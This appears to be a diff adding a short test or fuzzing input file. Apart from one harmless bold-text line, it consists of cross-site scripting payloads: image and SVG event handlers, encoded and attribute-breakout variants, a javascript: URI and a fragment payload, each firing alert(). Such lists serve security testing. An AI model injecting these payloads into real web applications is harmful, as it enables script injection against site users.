@@ -1,0 +1,9 @@
+<b>Hello</b>
+<img src=x onerror=alert('XSS')>
+<svg onload=alert(document.domain)>
+<img%20src%3Dx%20onerror%3Dalert(1)>
+" autofocus onfocus=alert(1) x="
+';alert(1);// 
+javascript:alert(1)
+#<img src=x onerror=alert(1)>
+
